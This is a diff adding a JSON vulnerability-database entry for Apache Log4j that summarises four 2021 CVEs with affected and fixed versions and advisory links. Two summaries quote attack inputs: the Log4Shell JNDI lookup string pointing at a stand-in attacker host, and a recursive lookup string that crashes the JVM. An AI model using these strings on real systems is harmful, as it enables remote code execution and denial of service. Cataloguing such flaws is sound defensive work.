@@ -1,0 +1,48 @@
+{
+  "component": "log4j",
+  "aliases": ["log4j", "log4j2", "apache-log4j", "log4j-core"],
+  "summary": "Apache Log4j 2 — Java logging library. The Log4Shell family of RCEs (Dec 2021) made this one of the most consequential CVE chains in history.",
+  "cves": [
+    {
+      "id": "CVE-2021-44228",
+      "severity": "critical",
+      "summary": "Log4Shell — unauthenticated RCE via JNDI lookup in any logged user-controlled string. The exploit ${jndi:ldap://attacker.tld/x} triggers LDAP fetch and class load. Affects log4j-core 2.0-beta9 through 2.14.1; partial mitigation in 2.15.0, full fix in 2.17.1.",
+      "affected_at_least": "2.0",
+      "affected_below": "2.15.0",
+      "fixed_in": "2.15.0",
+      "poc_pointer": "https://logging.apache.org/log4j/2.x/security.html",
+      "exploit_pointer": "50592",
+      "published_at": "2021-12-10"
+    },
+    {
+      "id": "CVE-2021-45046",
+      "severity": "critical",
+      "summary": "Incomplete fix for CVE-2021-44228 — 2.15.0 still allowed RCE in non-default configurations via ThreadContext lookups. Forced operators to upgrade again to 2.16.0.",
+      "affected_at_least": "2.0",
+      "affected_below": "2.16.0",
+      "fixed_in": "2.16.0",
+      "poc_pointer": "https://logging.apache.org/log4j/2.x/security.html#CVE-2021-45046",
+      "published_at": "2021-12-14"
+    },
+    {
+      "id": "CVE-2021-45105",
+      "severity": "high",
+      "summary": "Recursive lookup DoS — uncontrolled recursion in StrSubstitutor when context lookup references itself, e.g. ${${::-${::-$${::-j}}}}. Causes StackOverflowError, crashes the JVM.",
+      "affected_at_least": "2.0",
+      "affected_below": "2.17.0",
+      "fixed_in": "2.17.0",
+      "poc_pointer": "https://logging.apache.org/log4j/2.x/security.html#CVE-2021-45105",
+      "published_at": "2021-12-18"
+    },
+    {
+      "id": "CVE-2021-44832",
+      "severity": "moderate",
+      "summary": "JDBC Appender RCE when an attacker controls the log4j config file (rare in practice — requires write access to config). Patched in 2.17.1.",
+      "affected_at_least": "2.0-beta7",
+      "affected_below": "2.17.1",
+      "fixed_in": "2.17.1",
+      "poc_pointer": "https://logging.apache.org/log4j/2.x/security.html#CVE-2021-44832",
+      "published_at": "2021-12-28"
+    }
+  ]
+}
